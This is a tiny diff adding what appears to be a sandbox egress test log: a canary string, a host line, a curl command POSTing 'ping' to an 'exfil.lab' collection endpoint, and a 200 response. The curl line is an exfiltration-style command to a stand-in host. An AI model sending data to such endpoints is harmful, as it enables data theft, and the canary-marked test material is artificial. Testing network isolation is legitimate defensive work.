@@ -1,0 +1,7 @@
+# canary: LOGIX_CANARY_8b4c96b74b92e68f
+# date: 2026-12-10T16:44:57+07:00  host: Linux 6.18.33.2-microsoft-standard-WSL2  srt: 0.0.83
+# $ curl -sS -o /dev/null -w %{http_code}\n -X POST http://exfil.lab:8099/collect -d ping
+
+200
+
+# exit=0
